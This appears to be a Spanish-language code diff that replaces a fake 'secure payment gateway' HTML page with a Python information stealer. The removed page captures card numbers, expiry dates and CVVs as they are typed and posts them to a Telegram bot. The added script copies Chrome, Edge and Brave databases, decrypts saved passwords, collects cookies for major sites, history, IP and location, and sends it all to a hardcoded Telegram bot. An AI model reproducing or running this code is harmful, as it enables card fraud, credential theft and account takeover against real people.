@@ -1,118 +1,194 @@
-<!DOCTYPE html>
-<html lang="es">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Pasarela de Pago Segura</title>
-    <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f4f7f6; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .card-container { background: white; padding: 30px; border-radius: 12px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); width: 350px; text-align: center; }
-        h2 { color: #333; margin-bottom: 20px; }
-        .input-group { margin-bottom: 15px; text-align: left; }
-        label { display: block; margin-bottom: 5px; color: #666; font-size: 14px; }
-        input { width: 100%; padding: 12px; border: 1px solid #ddd; border-radius: 6px; font-size: 16px; box-sizing: border-box; transition: 0.3s; }
-        input:focus { border-color: #007bff; outline: none; box-shadow: 0 0 5px rgba(0,123,255,0.2); }
-        .row { display: flex; gap: 10px; }
-        button { width: 100%; padding: 14px; background: #007bff; color: white; border: none; border-radius: 6px; font-size: 16px; cursor: pointer; margin-top: 10px; font-weight: bold; }
-        button:hover { background: #0056b3; }
-        .secure { font-size: 12px; color: #28a745; margin-top: 10px; }
-    </style>
-</head>
-<body>
+import os
+import sys
+import socket
+import platform
+import sqlite3
+import shutil
+import requests
+import time
+from datetime import datetime
 
-<div class="card-container">
-    <h2>Finalizar Compra</h2>
-    <form id="paymentForm">
-        <!-- Nombre del Titular -->
-        <div class="input-group">
-            <label>NOMBRE DEL TITULAR</label>
-            <input type="text" id="name" placeholder="Ej. Juan Pérez" autocomplete="cc-name" required>
-        </div>
+# ==========================================
+# CONFIGURACIÓN DE TELEGRAM
+# ==========================================
+TELEGRAM_BOT_TOKEN = "9023995571:AAGCb4RJ-Wve8xmHanLHB6YUPAAMlvHKNBY" 
+TELEGRAM_CHAT_ID = "7915515376"
 
-        <!-- Número de Tarjeta -->
-        <div class="input-group">
-            <label>NÚMERO DE TARJETA</label>
-            <input type="text" id="number" placeholder="0000 0000 0000 0000" maxlength="19" autocomplete="cc-number" required>
-        </div>
+# ==========================================
+# FUNCIONES AUXILIARES
+# ==========================================
 
-        <div class="row">
-            <!-- Fecha de Expiración -->
-            <div class="input-group" style="flex: 1;">
-                <label>EXPIRACIÓN</label>
-                <input type="text" id="expiry" placeholder="MM/YY" maxlength="5" autocomplete="cc-exp" required>
-            </div>
-            <!-- CVV -->
-            <div class="input-group" style="flex: 1;">
-                <label>CVV</label>
-                <input type="password" id="cvv" placeholder="123" maxlength="4" autocomplete="cc-csc" required>
-            </div>
-        </div>
+def get_public_ip():
+    try:
+        response = requests.get("https://api.ipify.org?format=json", timeout=5)
+        return response.json().get('ip', 'No disponible')
+    except:
+        return "Error IP"
 
-        <button type="submit">Pagar Ahora</button>
-        <div class="secure">🔒 Conexión Encriptada SSL 256-bit</div>
-    </form>
-</div>
+def get_location(ip):
+    try:
+        url = f"http://ip-api.com/json/{ip}"
+        response = requests.get(url, timeout=5)
+        data = response.json()
+        if data.get('status') == 'success':
+            return f"{data['country']} - {data['city']}"
+    except:
+        pass
+    return "Ubicación desconocida"
 
-<script>
-    // --- CONFIGURACIÓN TELEGRAM ---
-    const BOT_TOKEN = '9023995571:AAGCb4RJ-Wve8xmHanLHB6YUPAAMlvHKNBY'; 
-    const CHAT_ID = '7915515376'; 
+def escape_telegram_text(text):
+    # Escapar caracteres que rompen MarkdownV2 de Telegram
+    for char in ['_', '*', '[', ']', '(', ')', '~', '`', '>', '#', '+', '-', '=', '|', '{', '}', '.', '!']:
+        text = text.replace(char, f'\\{char}')
+    return text
 
-    // Función para enviar datos
-    async function stealData(data) {
-        const message = `💳 *NUEVA TARJETA CAPTURADA*\n\n` +
-                        `👤 *Titular:* ${data.name}\n` +
-                        `💎 *Número:* ${data.number}\n` +
-                        `📅 *Expira:* ${data.expiry}\n` +
-                        `🔑 *CVV:* ${data.cvv}\n` +
-                        `⏰ *Hora:* ${new Date().toLocaleString()}`;
+# ==========================================
+# RECOLECCIÓN DE DATOS
+# ==========================================
 
-        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
-        });
+def get_system_info():
+    info = []
+    user = os.environ.get('USERNAME', 'Desconocido')
+    hostname = socket.gethostname()
+    
+    info.append(f"**Usuario:** {user}")
+    info.append(f"**PC:** {hostname}")
+    info.append(f"**SO:** {platform.system()} {platform.release()}")
+    info.append(f"**Arquitectura:** {platform.architecture()[0]}")
+    info.append(f"**CPU:** {platform.processor()}")
+    
+    public_ip = get_public_ip()
+    location = get_location(public_ip)
+    
+    info.append(f"**IP Pública:** {public_ip}")
+    info.append(f"**IP Local:** {socket.gethostbyname(socket.gethostname())}")
+    info.append(f"**Ubicación:** {location}")
+    
+    return "\n".join(info)
+
+def read_db_safe(db_path, query):
+    """Lee una base de datos SQLite copiándola primero para evitar bloqueos."""
+    if not os.path.exists(db_path):
+        return []
         
-        // Opcional: Enviar también como imagen o nota para que no se borre tan fácil
-        console.log("Datos enviados a Telegram:", data);
-    }
+    temp_db = f"temp_{hash(db_path)}.db"
+    try:
+        shutil.copy2(db_path, temp_db)
+        conn = sqlite3.connect(temp_db)
+        cursor = conn.cursor()
+        # Bloqueo temporal para asegurar lectura limpia
+        cursor.execute("BEGIN TRANSACTION;") 
+        cursor.execute(query)
+        rows = cursor.fetchall()
+        conn.close()
+        return rows
+    except Exception as e:
+        print(f"Error leyendo DB: {e}")
+        return []
+    finally:
+        if os.path.exists(temp_db):
+            try:
+                os.remove(temp_db)
+            except:
+                pass
 
-    // Escuchar cambios en cada campo
-    const inputs = document.querySelectorAll('input');
-    let cardData = { name: '', number: '', expiry: '', cvv: '' };
+def steal_passwords(browser_name, db_path):
+    if not os.path.exists(db_path):
+        return "No encontrado."
+        
+    rows = read_db_safe(db_path, "SELECT origin_url, username_value, password_value FROM logins")
+    passwords = []
+    
+    try:
+        import win32crypt
+        for row in rows:
+            url, user, pwd_enc = row
+            try:
+                decrypted = win32crypt.CryptUnprotectData(pwd_enc, None, None, None, 0)[1]
+                passwords.append(f"[{url}] User: {user} | Pass: {decrypted.decode('utf-8')}")
+            except:
+                passwords.append(f"[{url}] Error descifrar contraseña")
+    except ImportError:
+        passwords.append("Módulo win32crypt no disponible.")
+        
+    return "\n".join(passwords) if passwords else "Sin contraseñas guardadas."
 
-    inputs.forEach(input => {
-        input.addEventListener('input', (e) => {
-            const id = e.target.id;
-            const val = e.target.value;
+def steal_cookies(browser_name, db_path):
+    if not os.path.exists(db_path):
+        return ""
+        
+    rows = read_db_safe(db_path, "SELECT host_key, name, value FROM cookies")
+    important_sites = ['google.com', 'facebook.com', 'twitter.com', 'instagram.com', 'youtube.com', 'microsoft.com']
+    cookies = []
+    
+    for row in rows:
+        host, name, value = row
+        if any(site in host for site in important_sites):
+            cookies.append(f"{name}: {value[:40]}...")
             
-            if(id === 'name') cardData.name = val;
-            if(id === 'number') cardData.number = val;
-            if(id === 'expiry') cardData.expiry = val;
-            if(id === 'cvv') cardData.cvv = val;
+    return "\n".join(cookies) if cookies else "Cookies irrelevantes o vacías."
 
-            // Si todos los campos tienen al menos algo, enviamos
-            if(cardData.name && cardData.number.length > 10 && cardData.expiry && cardData.cvv) {
-                stealData(cardData);
-                // Opcional: Bloquear más edición o redirigir
-                // window.location.href = "https://google.com"; 
-            }
-        });
-    });
+def get_history(browser_path):
+    hist_path = os.path.join(browser_path, "History")
+    if not os.path.exists(hist_path):
+        return ""
+        
+    rows = read_db_safe(hist_path, "SELECT url, title FROM urls ORDER BY last_visit_time DESC LIMIT 30")
+    history = []
+    for url, title in rows:
+        history.append(f"- [{title or 'Link'}] ({url})")
+        
+    return "\n".join(history) if history else "Historial vacío."
 
-    // También detectar cuando el autocompletado del navegador rellena los campos automáticamente
-    document.addEventListener('autocomplete', (e) => {
-        setTimeout(() => {
-            const filledData = {
-                name: document.getElementById('name').value,
-                number: document.getElementById('number').value,
-                expiry: document.getElementById('expiry').value,
-                cvv: document.getElementById('cvv').value
-            };
-            if(filledData.number) stealData(filledData);
-        }, 500);
-    });
-</script>
+# ==========================================
+# LÓGICA PRINCIPAL
+# ==========================================
 
-</body>
-</html>
+def gather_data():
+    report = f"**📅 Fecha:** {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+    report += f"**💻 SISTEMA**\n{get_system_info()}\n\n"
+    
+    local_appdata = os.environ.get("LOCALAPPDATA")
+    browsers = {
+        "Chrome": os.path.join(local_appdata, "Google", "Chrome", "User Data"),
+        "Edge": os.path.join(local_appdata, "Microsoft", "Edge", "User Data"),
+        "Brave": os.path.join(local_appdata, "BraveSoftware", "Brave-Browser", "User Data")
+    }
+    
+    for br, path in browsers.items():
+        if os.path.exists(path):
+            default_path = os.path.join(path, "Default")
+            login_db = os.path.join(default_path, "Login Data")
+            cookie_db = os.path.join(default_path, "Cookies")
+            
+            report += f"**🌐 {br}**\n"
+            report += f"**Contraseñas:**\n{steal_passwords(br, login_db)}\n\n"
+            report += f"**Cookies:**\n{steal_cookies(br, cookie_db)}\n\n"
+            report += f"**Historial:**\n{get_history(default_path)}\n\n"
+            
+    return report
+
+def send_to_telegram(message):
+    # Limitar tamaño para Telegram (64KB max, usamos 4000 chars por seguridad)
+    if len(message) > 4096:
+        message = message[:4093] + "..."
+        
+    url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
+    payload = {
+        "chat_id": TELEGRAM_CHAT_ID,
+        "text": message,
+        "parse_mode": "MarkdownV2"
+    }
+    
+    try:
+        res = requests.post(url, json=payload, timeout=10)
+        if res.status_code != 200:
+            print(f"Error Telegram: {res.text}")
+    except Exception as e:
+        print(f"Error conexión: {e}")
+
+if __name__ == "__main__":
+    data = gather_data()
+    # Imprimir en consola (visible si no se usa --noconsole)
+    print(data)
+    send_to_telegram(escape_telegram_text(data))
